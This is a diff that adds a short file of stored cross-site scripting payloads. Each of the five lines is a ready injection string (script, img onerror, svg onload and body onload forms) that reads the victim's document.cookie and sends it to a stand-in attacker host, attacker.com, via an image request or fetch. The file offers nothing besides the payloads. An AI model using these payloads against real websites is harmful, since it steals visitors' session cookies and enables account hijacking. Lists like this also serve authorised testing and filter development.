@@ -1,0 +1,6 @@
+# Stored XSS Payloads
+<script>new Image().src="http://attacker.com/steal?cookie="+document.cookie</script>
+<script>fetch('http://attacker.com/log',{method:'POST',body:document.cookie})</script>
+<img src=x onerror="new Image().src='http://attacker.com/?c='+document.cookie">
+<svg onload="fetch('http://attacker.com/log?c='+document.cookie)">
+<body onload="var i=new Image();i.src='http://attacker.com/?'+document.cookie;">
